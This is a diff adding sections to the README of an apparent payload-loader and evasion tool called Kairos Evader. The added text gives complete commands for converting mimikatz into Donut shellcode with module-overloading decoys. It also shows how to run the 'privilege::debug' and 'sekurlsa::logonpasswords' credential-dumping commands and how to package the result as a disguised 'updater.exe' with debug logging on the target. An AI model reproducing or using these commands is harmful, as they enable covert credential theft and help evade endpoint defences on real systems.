@@ -106,7 +106,68 @@ Full help
 ```bash
 python3 kairos_evader.py -h
 ```
+Diagnose loader issues and keep build artifacts
+```bash
+python3 kairos_evader.py --payload payload.bin --exe updater.exe --console --debug --keep-temp build_tmp
+```
+`--debug` builds the loader with checks for BCrypt/VirtualAlloc/VirtualProtect
+failures, unhandled-exception reporting, and logging to `%TEMP%\kairos_debug.log`
+on the target. GUI builds also show an error dialog for fatal loader errors.
+`--keep-temp DIR` retains `loader.c`, `payload.enc`, `payload_raw.bin`, and the
+intermediate object file so you can inspect or rebuild manually.
+
 ## PE Payloads
+
+When `--payload` is a PE file (EXE, DLL, or .NET assembly), Kairos Evader
+converts it with Donut automatically. Both the standalone `donut` binary
+(preferred when found on `PATH`, or set with `--donut PATH`) and the
+`donut-shellcode` Python module are supported. Kairos supplies the input path
+(`-i`) itself; any `-i`/`--input`/`--file` in `--donut-args` is ignored.
+
+### Direct PE conversion
+
+Recent MSVC/UCRT payloads (e.g. mimikatz builds with a `.fptable` section) can
+crash in Donut's default in-memory mapping before their entrypoint runs
+(Donut issue #173). Pass `--donut-decoy` to enable module overloading:
+
+```bash
+python3 kairos_evader.py \
+  --payload mimikatz.exe \
+  --exe updater.exe \
+  --console \
+  --donut-decoy \
+  --donut-args '-p "\"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\""'
+```
+
+`--donut-decoy` uses `C:\Windows\System32\ieframe.dll` by default; pass
+`--donut-decoy PATH` to choose another large system DLL. It works with both
+Donut backends (`-j` for the CLI, `decoy=` for the Python module), and an
+explicit `-j`/`--decoy` in `--donut-args` takes precedence over the flag. If a
+PE has a `.fptable` section and no decoy was supplied, Kairos prints a warning
+suggesting `--donut-decoy`.
+
+When passing quoted arguments to `--donut-args`, wrap the whole value in single
+quotes and escape inner quotes with `\"` as shown above, or rely on simple
+single-word arguments without spaces.
+
+### Prebuilt shellcode from Donut
+
+If you generate shellcode with Donut yourself, embed the decoy there and then
+wrap the resulting `.bin`:
+
+```bash
+donut -f 1 -a 2 -i mimikatz.exe -o mimikatz.bin \
+  -j "C:\Windows\System32\ieframe.dll" \
+  -p "\"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\""
+
+python3 kairos_evader.py --payload mimikatz.bin --exe updater.exe --console
+```
+
+Raw shellcode defaults to a GUI (no-console) EXE, so pass `--console` if the
+payload prints output or needs a visible console. For 32-bit shellcode, use
+`donut -a 1 ...` and add `--donut-arch x86` to Kairos. `--donut-decoy` only
+applies to PE inputs and is unnecessary for a prebuilt `.bin` because the decoy
+is already embedded in the shellcode.
 
 `--donut-args` accepts the normal Donut switches (`-p/--params`, `-c/--class`,
 `-m/--method`, `-r/--runtime`, `-e/--entropy`, `-b/--bypass`, `-z/--compress`,
